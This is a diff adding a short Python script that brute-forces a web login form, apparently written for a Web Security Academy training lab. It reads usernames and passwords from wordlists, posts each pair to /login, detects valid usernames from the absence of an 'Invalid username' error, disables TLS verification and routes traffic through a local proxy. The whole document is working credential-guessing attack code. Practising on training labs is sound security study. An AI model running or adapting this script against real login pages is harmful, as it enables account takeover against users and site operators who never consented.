@@ -1,0 +1,33 @@
+import requests
+import re
+import urllib3
+
+urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
+url = "https://0ad90080040b935d80e0946a00cb00f8.web-security-academy.net"
+session = requests.Session()
+
+def check_if_user_connected(data):
+    regex_output = re.search(r"Invalid\susername", data)
+    if regex_output == None:
+        print("this may be it")
+        return True
+    else:
+        return False
+
+stop_brute_force = False
+with open("usernames.txt", "r", encoding="utf-8") as u:
+    for username in u:
+        if stop_brute_force == True:
+            break
+
+        username = username.strip()
+        with open("passwords.txt", "r", encoding="utf-8") as f:
+            for password in f:
+                password = password.strip()
+                response = session.post(url=url+"/login", data="username=" + username + "&password="+password+"&Login=Login", proxies={"https":"http://192.168.20.186:8080"}, headers={"Content-Type":"application/x-www-form-urlencoded"}, verify=False)
+                if check_if_user_connected(response.text):
+                    print("The username is: " + username)
+                    print("The password is: " + password)
+                    stop_brute_force = True
+                    break
+print("done")
